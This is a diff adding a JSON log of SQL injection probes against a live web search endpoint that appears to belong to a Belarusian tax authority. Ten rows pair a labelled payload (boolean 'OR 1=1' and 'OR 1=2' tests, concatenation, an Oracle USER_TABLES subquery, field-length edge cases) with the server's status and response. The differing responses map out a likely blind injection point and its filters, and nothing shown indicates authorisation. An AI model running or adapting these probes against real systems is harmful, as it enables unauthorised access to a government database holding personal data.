@@ -1,0 +1,96 @@
+{
+ "generatedAt": "2026-12-20T09:01:20.913133Z",
+ "target": "https://grp.nalog.gov.by/findPerson/dispatch/SearchDataAction",
+ "rows": [
+  {
+   "label": "baseline: несуществующий УНП",
+   "payload": "111111111",
+   "payloadBytes": 9,
+   "status": 200,
+   "bytes": 153,
+   "seconds": 0.58,
+   "body": "//EX[2,1,[\"com.gwtplatform.dispatch.shared.ActionException/2451163915\",\"По заданным критериям данных не найдено.\"],0,7]"
+  },
+  {
+   "label": "истинное условие",
+   "payload": "x' OR 1=1 --",
+   "payloadBytes": 12,
+   "status": 200,
+   "bytes": 107,
+   "seconds": 1.31,
+   "body": "//OK[0,2,1,[\"by.sws.grp.shared.dispatch.SearchDataResult/3130186957\",\"java.util.ArrayList/4159755760\"],0,7]"
+  },
+  {
+   "label": "ложное условие",
+   "payload": "x' OR 1=2 --",
+   "payloadBytes": 12,
+   "status": 200,
+   "bytes": 153,
+   "seconds": 0.57,
+   "body": "//EX[2,1,[\"com.gwtplatform.dispatch.shared.ActionException/2451163915\",\"По заданным критериям данных не найдено.\"],0,7]"
+  },
+  {
+   "label": "отброшенный символ >",
+   "payload": "x' OR 1>0 OR '1'='1",
+   "payloadBytes": 19,
+   "status": 200,
+   "bytes": 154,
+   "seconds": 0.58,
+   "body": "//EX[2,1,[\"com.gwtplatform.dispatch.shared.ActionException/2451163915\",\"Использование спецсимволов недопустимо.\"],0,7]"
+  },
+  {
+   "label": "незакрытая кавычка",
+   "payload": "x' OR 1=1'",
+   "payloadBytes": 10,
+   "status": 200,
+   "bytes": 153,
+   "seconds": 0.57,
+   "body": "//EX[2,1,[\"com.gwtplatform.dispatch.shared.ActionException/2451163915\",\"По заданным критериям данных не найдено.\"],0,7]"
+  },
+  {
+   "label": "конкатенация ||",
+   "payload": "x' OR 'a'||'b'='ab'",
+   "payloadBytes": 19,
+   "status": 500,
+   "bytes": 57,
+   "seconds": 0.57,
+   "body": "The call failed on the server; see server log for details"
+  },
+  {
+   "label": "точка с запятой",
+   "payload": "x' OR 1=1; OR '1'='1",
+   "payloadBytes": 20,
+   "status": 200,
+   "bytes": 153,
+   "seconds": 0.57,
+   "body": "//EX[2,1,[\"com.gwtplatform.dispatch.shared.ActionException/2451163915\",\"По заданным критериям данных не найдено.\"],0,7]"
+  },
+  {
+   "label": "подзапрос по словарю",
+   "payload": "x' OR (SELECT COUNT(*) FROM USER_TABLES)>0 --",
+   "payloadBytes": 45,
+   "status": 200,
+   "bytes": 154,
+   "seconds": 0.57,
+   "body": "//EX[2,1,[\"com.gwtplatform.dispatch.shared.ActionException/2451163915\",\"Использование спецсимволов недопустимо.\"],0,7]"
+  },
+  {
+   "label": "поле на границе лимита (100 B)",
+   "payload": "x' OR 1=1 --                                                                                        ",
+   "payloadBytes": 100,
+   "status": 200,
+   "bytes": 107,
+   "seconds": 1.29,
+   "body": "//OK[0,2,1,[\"by.sws.grp.shared.dispatch.SearchDataResult/3130186957\",\"java.util.ArrayList/4159755760\"],0,7]"
+  },
+  {
+   "label": "поле за лимитом (101 B)",
+   "payload": "x' OR 1=1 --                                                                                         ",
+   "payloadBytes": 101,
+   "status": 200,
+   "bytes": 200,
+   "seconds": 0.58,
+   "body": "//EX[2,1,[\"com.gwtplatform.dispatch.shared.ActionException/2451163915\",\"Возникли сложности при поиске! Попробуйте позже повторить запрос.\"],0,7]"
+  }
+ ]
+}
